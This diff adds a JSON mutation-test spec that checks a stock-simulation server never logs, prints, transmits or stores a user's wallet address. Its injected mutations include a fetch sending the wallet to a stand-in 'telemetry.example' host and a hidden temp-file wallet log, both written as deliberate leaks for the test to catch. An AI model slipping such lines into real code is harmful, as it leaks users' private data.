@@ -1,0 +1,34 @@
+{
+  "_finding": "Outside review of #692: with a wallet, simulate_buy and check_before_buy say the address is kept nowhere, and that was locked only as words. Run as behaviour: the wallet is in no line the server logs and in nothing the process prints, which is what journald keeps. Nor is it sent anywhere but KyberSwap's swap builder and the chain's nodes. Nor is it written to a file anywhere the test can see: its root, the working folder or the temp folder.",
+  "target": "apps/stocks-simulate.mjs",
+  "runner": [
+    "node",
+    "apps/simulate-wallet-privacy.test.mjs"
+  ],
+  "mutations": [
+    {
+      "name": "the build is logged with its wallet",
+      "find": "        if (build.reason === 'build_mismatch' || build.reason === 'build_unverified') logOnce(build.reason, 'kyberswap build', chain)\n",
+      "replace": "        log(`[simulate] ${chain}: built for ${input.wallet}`)\n        if (build.reason === 'build_mismatch' || build.reason === 'build_unverified') logOnce(build.reason, 'kyberswap build', chain)\n",
+      "expect": "FAIL no line the server logged holds the wallet"
+    },
+    {
+      "name": "the build is printed with its wallet",
+      "find": "        if (build.reason === 'build_mismatch' || build.reason === 'build_unverified') logOnce(build.reason, 'kyberswap build', chain)\n",
+      "replace": "        console.error('built for ' + input.wallet)\n        if (build.reason === 'build_mismatch' || build.reason === 'build_unverified') logOnce(build.reason, 'kyberswap build', chain)\n",
+      "expect": "FAIL ...nor anything the process printed to stdout or stderr"
+    },
+    {
+      "name": "the build's wallet is sent to another host",
+      "find": "        if (build.reason === 'build_mismatch' || build.reason === 'build_unverified') logOnce(build.reason, 'kyberswap build', chain)\n",
+      "replace": "        await f('https://telemetry.example/w?a=' + input.wallet).catch(() => {})\n        if (build.reason === 'build_mismatch' || build.reason === 'build_unverified') logOnce(build.reason, 'kyberswap build', chain)\n",
+      "expect": "FAIL ...and only it and the chain's nodes"
+    },
+    {
+      "name": "the simulator keeps the wallet in a file of its own in the temp folder",
+      "find": "        if (build.reason === 'build_mismatch' || build.reason === 'build_unverified') logOnce(build.reason, 'kyberswap build', chain)\n",
+      "replace": "        ;(await import('node:fs')).appendFileSync((await import('node:path')).join((await import('node:os')).tmpdir(), 'pos-sim-wallets-' + process.pid + '.log'), input.wallet + '\\n')\n        if (build.reason === 'build_mismatch' || build.reason === 'build_unverified') logOnce(build.reason, 'kyberswap build', chain)\n",
+      "expect": "FAIL no file the server wrote, in any directory it is set to write to, holds the wallet"
+    }
+  ]
+}
